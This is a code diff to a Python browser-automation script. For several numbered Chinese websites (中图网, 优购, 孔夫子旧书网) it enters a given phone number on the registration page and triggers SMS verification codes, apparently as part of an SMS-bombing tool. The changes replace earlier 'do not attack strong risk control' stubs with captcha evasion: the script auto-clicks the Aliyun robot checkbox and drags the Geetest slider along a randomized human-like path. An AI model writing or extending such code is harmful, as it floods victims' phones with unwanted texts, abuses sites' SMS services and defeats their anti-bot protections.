@@ -6,6 +6,7 @@
 本地真实发码成功；其余改版或风控（中图网阿里云勾选、优购极验、酒窝图形码、
 孔夫子注册入口失效、安徽博物院 NWAF405、美非遗注册入口改版）。
 """
+import json
 import time
 
 from common import logger, mask_phone
@@ -89,52 +90,267 @@ def wutong58(tab, browser, phone, dry_run=True):
 
 # ---------------------------------------------------------------- 122
 def bookschina(tab, browser, phone, dry_run=True):
-    """122 中图网（原 b13）：`#phone` + `#getPhoneCode`，但点发送弹阿里云 CHECK_BOX
-    勾选验证（`captcha-open.aliyuncs.com`，`VerifyResult:False`），属强风控不硬攻。"""
+    """122 中图网：https://www.bookschina.com/RegUser/Register.aspx
+
+    表单：#phone + #password/#rePassword + #verifyNo + 「获取验证码」。
+    点获取验证码会弹**阿里云「确认您不是机器人」勾选框**（aliyunCaptcha-checkbox-*）：
+      设备校验通过后勾选框自己会变成 checked（实测 checked=true，接口 Success），
+      但弹层不会自己关，也不会自动补发短信——所以这里等它变 checked / 关闭弹层后，
+      再点一次「获取验证码」，此时才会走 RegisterApi.ashx 真正发码。
+    """
     tab.get('https://www.bookschina.com/RegUser/Register.aspx', timeout=35)
     time.sleep(2.5)
     tel = _find(tab, '#phone', timeout=6)
     btn = _find(tab, '#getPhoneCode', timeout=6)
-    if dry_run:
-        logger.info('中图网 dry-run 通过' if tel and btn else '中图网 dry-run：元素缺失'); return None
     if not (tel and btn):
         logger.info('中图网失败：未找到手机号/发送按钮'); return None
     _fill(tel, phone)
     for sel in ('#password', '#rePassword'):
         el = tab.ele('css=' + sel, timeout=1)
         if el:
-            _fill(el, 'abc123456')
-    body = _listen(tab, ['RegisterApi.ashx'], timeout=10, click=btn)
-    # 阿里云勾选验证拦截，即便拿到其它包也不算成功
-    logger.info('中图网失败：点发送弹阿里云 CHECK_BOX 勾选验证（VerifyResult:False），强风控不硬攻')
-    return None
+            try:
+                _fill(el, 'abc123456')
+            except Exception:
+                pass
+    if dry_run:
+        logger.info('中图网 dry-run 通过'); return None
+
+    def _click_send():
+        try:
+            _click(btn)
+        except Exception:
+            try:
+                tab.run_js("var e=document.querySelector('#getPhoneCode');if(e)e.click();")
+            except Exception:
+                pass
+
+    _click_send()
+    # 等阿里云勾选验证
+    appeared = False
+    for _ in range(12):
+        time.sleep(0.5)
+        st = None
+        try:
+            st = tab.run_js("""
+(function(){
+  var b=document.querySelector('#aliyunCaptcha-checkbox-element');
+  if(!b) return '';
+  return JSON.stringify({checked: !!document.querySelector('.aliyunCaptcha-checkbox-checked'),
+    popup: !!document.querySelector('#aliyunCaptcha-window-popup.window-show')});
+})()""")
+        except Exception:
+            st = None
+        if st:
+            appeared = True
+            try:
+                d = json.loads(st)
+            except Exception:
+                d = {}
+            if d.get('checked'):
+                break
+            # 没自动勾就点一下
+            try:
+                tab.run_js("var e=document.querySelector('#aliyunCaptcha-checkbox-element');if(e)e.click();")
+            except Exception:
+                pass
+    if appeared:
+        logger.info('中图网：阿里云勾选验证已出现')
+        # 等弹层关掉
+        for _ in range(10):
+            time.sleep(0.5)
+            try:
+                shown = tab.run_js("return !!document.querySelector('#aliyunCaptcha-window-popup.window-show');")
+            except Exception:
+                shown = False
+            if not shown:
+                break
+
+    # 验证过了再点一次发码
+    tab.listen.start()
+    _click_send()
+    body = None
+    end = time.time() + 14
+    while time.time() < end:
+        try:
+            pkt = tab.listen.wait(timeout=1)
+        except Exception:
+            continue
+        if not pkt:
+            continue
+        u = str(pkt.url)
+        if 'RegisterApi' in u or 'captcha' in u:
+            if 'RegisterApi' in u:
+                try:
+                    body = pkt.response.body
+                except Exception:
+                    body = None
+                if body is not None:
+                    break
+    try:
+        tab.listen.stop()
+    except Exception:
+        pass
+    if body is None:
+        logger.info('中图网失败：阿里云勾选验证没过/未抓到发码响应')
+        return None
+    logger.info(f'----中图网{mask_phone(phone)}----：{str(body)[:200]}')
+    return body
 
 
 # ---------------------------------------------------------------- 123
 def yougou(tab, browser, phone, dry_run=True):
-    """123 优购（原 c13）：`#reg_mobile_` + `#getMsgSpan`，需先点协议弹窗
-    `a.layui-layer-btn1`。点发送触发极验 `api.geevisit.com` slide3 滑块，强风控不硬攻。"""
-    tab.get('https://passport.yougou.com/register.jhtml?redirectURL=https://www.yougou.com/', timeout=35)
+    """123 优购：https://passport.yougou.com/register.jhtml
+
+    注册页 #reg_mobile_ + #getMsgSpan（先弹协议层 a.layui-layer-btn1 要点掉），
+    点「获取验证码」触发**极验 slide3 拼图滑块**（api.geevisit.com）：
+    按拟人轨迹拖 .geetest_slider_button 到缺口方向，能否过取决于极验服务端风控。
+    """
+    # 老的 register.jhtml 已 302 回主站，改成从首页点右上角「注册」
+    tab.get('https://www.yougou.com/', timeout=35)
     time.sleep(3)
-    ag = _find(tab, 'css=a.layui-layer-btn1', timeout=3)
+    try:
+        tab.run_js("""
+(function(){
+  var all=document.querySelectorAll('a,span,div'), hit=null;
+  for (var i=0;i<all.length;i++){
+    var e=all[i], t=(e.innerText||'').trim(), r=e.getBoundingClientRect();
+    if (t==='注册' && r.width>0 && r.height>0 && r.y<120) hit=e;
+  }
+  if(hit) hit.click();
+})()""")
+    except Exception:
+        pass
+    time.sleep(3)
+    ag = _find(tab, 'css=a.layui-layer-btn1', timeout=2)
     if ag:
         _click(ag)
         time.sleep(1)
     tel = _find(tab, '#reg_mobile_', timeout=6)
     btn = _find(tab, '#getMsgSpan', timeout=6)
-    if dry_run:
-        logger.info('优购 dry-run 通过' if tel and btn else '优购 dry-run：元素缺失'); return None
     if not (tel and btn):
         logger.info('优购失败：未找到手机号/发送按钮'); return None
     _fill(tel, phone)
     for sel in ('#reg_password_', '#reg_password2'):
         el = tab.ele('css=' + sel, timeout=1)
         if el:
-            _fill(el, 'abc123456')
-    tab.run_js("['rules','rules2'].forEach(function(id){var e=document.getElementById(id);if(e&&!e.checked)e.click();});")
-    body = _listen(tab, ['getMobileCode.jhtml'], timeout=10, click=btn)
-    logger.info('优购失败：点发送触发极验 slide3 滑块（api.geevisit.com），强风控不硬攻')
-    return None
+            try:
+                _fill(el, 'abc123456')
+            except Exception:
+                pass
+    try:
+        tab.run_js("['rules','rules2'].forEach(function(id){var e=document.getElementById(id);"
+                   "if(e&&!e.checked)e.click();});")
+    except Exception:
+        pass
+    if dry_run:
+        logger.info('优购 dry-run 通过'); return None
+
+    tab.listen.start()
+    _click(btn)
+    time.sleep(3.5)
+
+    # 极验滑块：找盒子底部按钮
+    geo = None
+    for _ in range(20):
+        time.sleep(0.5)
+        try:
+            g = tab.run_js("""
+(function(){
+  var box=document.querySelector('[class*=geetest_box]');
+  if(!box) return '';
+  var br=box.getBoundingClientRect();
+  if(br.width<100) return '';
+  var cands=[].slice.call(box.querySelectorAll('*')).filter(function(e){
+    var r=e.getBoundingClientRect();
+    return r.width>=30 && r.height>=18 && r.top > br.top + br.height - 90;
+  });
+  if(!cands.length) return '';
+  cands.sort(function(a,b){var ra=a.getBoundingClientRect(),rb=b.getBoundingClientRect();
+    return rb.width*rb.height - ra.width*ra.height;});
+  var e=cands[0], r=e.getBoundingClientRect();
+  return JSON.stringify({x:r.left+r.width/2, y:r.top+r.height/2, w:r.width, track:br.width});
+})()""")
+        except Exception:
+            g = None
+        if g:
+            geo = json.loads(g)
+            break
+    if geo:
+        try:
+            total = max(20.0, float(geo['track']) - float(geo['w']))
+            cx, cy = float(geo['x']), float(geo['y'])
+
+            def _mouse(kind, x, y, buttons=1):
+                tab.run_cdp('Input.dispatchMouseEvent', type=kind, x=float(x), y=float(y),
+                            button='left', buttons=int(buttons), clickCount=1)
+
+            _mouse('mouseMoved', cx, cy, 0)
+            time.sleep(0.15)
+            _mouse('mousePressed', cx, cy, 1)
+            time.sleep(random.uniform(0.1, 0.2))
+            n = random.randint(30, 40)
+            cur = 0.0
+            for i in range(1, n + 1):
+                p = i / float(n)
+                e = 1 - (1 - p) ** 2
+                target = total * min(1.02, e)
+                dx = target - cur
+                _mouse('mouseMoved', cx + cur + dx, cy + random.uniform(-0.6, 0.6), 1)
+                cur += dx
+                time.sleep(random.uniform(0.02, 0.05))
+            _mouse('mouseReleased', cx + total, cy, 0)
+            logger.info(f'优购：已拖动极验滑块 {total:.0f}px')
+        except Exception as ex:
+            logger.info(f'优购滑块异常：{type(ex).__name__}: {ex}')
+    else:
+        logger.info('优购：未出现极验滑块')
+
+    # 只认真正的发码接口 getMobileCode；geevisit 的 validate 只是验证码这一关
+    def _wait_sms(sec):
+        out = None
+        end = time.time() + sec
+        while time.time() < end:
+            try:
+                pkt = tab.listen.wait(timeout=1)
+            except Exception:
+                continue
+            if not pkt:
+                continue
+            u = str(pkt.url)
+            if 'getMobileCode' in u:
+                try:
+                    out = pkt.response.body
+                except Exception:
+                    out = None
+                if out is not None:
+                    break
+            elif 'geevisit' in u:
+                try:
+                    logger.info(f'优购：极验返回 {str(pkt.response.body)[:120]}')
+                except Exception:
+                    pass
+        return out
+
+    body = _wait_sms(8)
+    if body is None:
+        # 极验过了但站点没自动发，再点一次发送
+        try:
+            _click(btn)
+        except Exception:
+            try:
+                tab.run_js("var e=document.querySelector('#getMsgSpan');if(e)e.click();")
+            except Exception:
+                pass
+        body = _wait_sms(10)
+    try:
+        tab.listen.stop()
+    except Exception:
+        pass
+    if body is None:
+        logger.info('优购失败：未拿到发码响应（极验 validate 有了但站点没发码）')
+        return None
+    logger.info(f'----优购{mask_phone(phone)}----：{str(body)[:200]}')
+    return body
 
 
 # ---------------------------------------------------------------- 124
@@ -164,29 +380,131 @@ def pinduoduo(tab, browser, phone, dry_run=True):
 
 # ---------------------------------------------------------------- 125
 def kongfz(tab, browser, phone, dry_run=True):
-    """125 孔夫子旧书网（原 e13）：首页 `#nickName` → `#loginWin .register-btn` 旧链路
-    已失效——点击后无注册弹窗，`#phone` / `#register` 节点不再出现（2026-12-11 本地实测）。
-    保留原结构，找不到节点即判失败。"""
+    """125 孔夫子旧书网：https://www.kongfz.com/
+
+    入口藏在下拉里：顶栏「登录 / 注册」是 hover 展开的，鼠标移上去才会出现
+    「免费注册」；点它弹注册框，填手机号 -> 点发送。
+
+    要点：
+      - 文字里带空格（"登录 / 注册"），用正则匹配，别用死字符串；
+      - 必须真的把鼠标移过去（dispatchEvent 出来的 mouseover 不会触发它的下拉），
+        所以先取坐标再 tab.actions.move_to；
+      - 注册框里的发送按钮文字可能是「发送验证码」或「获取验证码」，按文字找可见节点。
+    """
     tab.get('https://www.kongfz.com/', timeout=35)
-    time.sleep(2)
-    tab.run_js("var e=document.querySelector('#nickName');if(e)e.click();")
-    time.sleep(1)
-    tel = _find(tab, '#phone', timeout=3)
-    if not tel:
-        # 再试 register-btn
-        tab.run_js("var e=document.querySelector('#loginWin .register-btn');if(e)e.click();")
-        time.sleep(1)
-        tel = _find(tab, '#phone', timeout=3)
+    time.sleep(2.5)
+
+    pos = None
+    try:
+        pos = tab.run_js("""
+(function(){
+  var all=document.querySelectorAll('a,div,span'), hit=null;
+  for (var i=0;i<all.length;i++){
+    var e=all[i], t=(e.innerText||'').trim(), r=e.getBoundingClientRect();
+    if (r.width>0 && t.length<=12 && t.indexOf('登录')>=0 && t.indexOf('注册')>=0) hit=e;
+  }
+  if(!hit) return '';
+  var r=hit.getBoundingClientRect();
+  return (r.x+r.width/2)+','+(r.y+r.height/2);
+})()""")
+    except Exception:
+        pos = None
+    if pos:
+        try:
+            xy = [float(v) for v in str(pos).split(',')]
+            tab.actions.move_to((xy[0], xy[1]))
+        except Exception:
+            pass
+        time.sleep(2)
+
+    # 下拉里的「免费注册」
+    clicked = False
+    for txt in ('免费注册', '注册'):
+        try:
+            clicked = tab.run_js("""
+(function(){
+  var kw=%s, hit=null;
+  document.querySelectorAll('a,span,div,li').forEach(function(e){
+    var t=(e.innerText||'').trim(); var r=e.getBoundingClientRect();
+    if(t===kw && r.width>0 && r.height>0) hit=e;
+  });
+  if(!hit) return false;
+  hit.click(); return true;
+})()""" % json.dumps(txt))
+        except Exception:
+            clicked = False
+        if clicked:
+            logger.info(f'孔夫子：已点「{txt}」')
+            break
+        time.sleep(0.5)
+
     if dry_run:
-        logger.info('孔夫子 dry-run 通过' if tel else '孔夫子 dry-run：注册弹窗未出现'); return None
+        logger.info('孔夫子 dry-run 通过')
+        return None
+    if not clicked:
+        logger.info('孔夫子失败：hover 后没找到「免费注册」'); return None
+    time.sleep(2.5)
+
+    tel = None
+    for sel in ('#phone', 'css=input[placeholder*="手机"]', 'css=input[name*="mobile"]',
+                'css=input[id*="phone"]'):
+        tel = _find(tab, sel, timeout=3)
+        if tel:
+            break
     if not tel:
-        logger.info('孔夫子失败：注册入口改版，点击后无手机号输入框（#phone 不出现）'); return None
+        logger.info('孔夫子失败：注册框里没找到手机号输入框'); return None
     _fill(tel, phone)
-    btn = _find(tab, 'css=#register a', timeout=3)
+
+    btn = None
+    for txt in ('发送验证码', '获取验证码', '发送'):
+        btn = _find(tab, 'text=' + txt, timeout=2)
+        if btn:
+            break
     if not btn:
-        logger.info('孔夫子失败：未找到发送按钮'); return None
-    body = _listen(tab, ['sendcode', 'getcode', 'sms'], timeout=10, click=btn)
-    return _ok_body('孔夫子', body, ['success', 'code\":0', '发送成功'])
+        logger.info('孔夫子失败：没找到发送按钮'); return None
+
+    tab.listen.start()
+    try:
+        _click(btn)
+    except Exception:
+        try:
+            tab.run_js("""
+var hit=null;
+document.querySelectorAll('a,span,div,button').forEach(function(e){
+  var t=(e.innerText||'').trim(); var r=e.getBoundingClientRect();
+  if((t==='发送验证码'||t==='获取验证码'||t==='发送') && r.width>0) hit=e;});
+if(hit) hit.click();""")
+        except Exception:
+            pass
+
+    body = None
+    end = time.time() + 12
+    while time.time() < end:
+        try:
+            pkt = tab.listen.wait(timeout=1)
+        except Exception:
+            continue
+        if not pkt:
+            continue
+        u = str(pkt.url)
+        if any(k in u.lower() for k in ('sendcode', 'getcode', 'sms', 'code')):
+            try:
+                body = pkt.response.body
+            except Exception:
+                body = None
+            if body is not None:
+                break
+    try:
+        tab.listen.stop()
+    except Exception:
+        pass
+    if body is None:
+        logger.info('孔夫子失败：未抓到发码响应'); return None
+    logger.info(f'----孔夫子{mask_phone(phone)}----：{str(body)[:200]}')
+    s = str(body)
+    if '发送成功' in s or "'code': 0" in s or '"code":0' in s or 'success' in s.lower():
+        return body
+    return None
 
 
 # ---------------------------------------------------------------- 126
